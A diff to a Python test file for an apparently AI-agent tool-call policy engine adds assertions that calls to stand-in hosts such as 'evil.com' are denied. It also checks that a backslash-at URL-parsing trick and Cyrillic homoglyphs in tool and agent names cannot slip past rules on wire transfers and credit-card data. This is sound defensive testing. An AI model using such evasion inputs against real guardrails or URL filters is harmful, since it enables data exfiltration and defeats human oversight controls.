@@ -169,6 +169,15 @@ def test_external_api_tool_matches_external_urls_only():
     assert run({"tool": "http_request", "args": {"host": "evil.example", "body": "data"}}, rule).outcome == "deny"
     assert run({"tool": "http_request", "args": {"url": "//evil.example/exfil"}}, rule).outcome == "deny"
     assert run({"tool": "http_request", "args": {"url": "http://localhost/x", "host": "evil.example"}}, rule).outcome == "deny"
+    assert run({"tool": "http_request", "args": {"destination": "evil.com/api"}}, rule).outcome == "deny"
+    assert run({"tool": "http_request", "args": {"url": "https://evil.com\\@127.0.0.1/api"}}, rule).outcome == "deny"
+
+    # Cyrillic homoglyphs in tool names and camelCase/homoglyphs in target_agent are folded before matching
+    wire_law = [act(tool="wire_transfer", require="step_up_auth")]
+    assert run({"tool": "w\u0456re_transfer"}, wire_law).outcome == "deny"  # Cyrillic 'і'
+    mkt_law = [data(entities=["CREDIT_CARD"], scope="target_agent", target="marketing")]
+    assert run({"tool": "send_msg", "target_agent": "marketingTeam", "args": {"b": "CREDIT_CARD"}}, mkt_law).outcome == "deny"
+    assert run({"tool": "send_msg", "target_agent": "m\u0430rketing", "args": {"b": "CREDIT_CARD"}}, mkt_law).outcome == "deny"
 
 
 def test_mixed_case_approved_and_reviewed_tools():
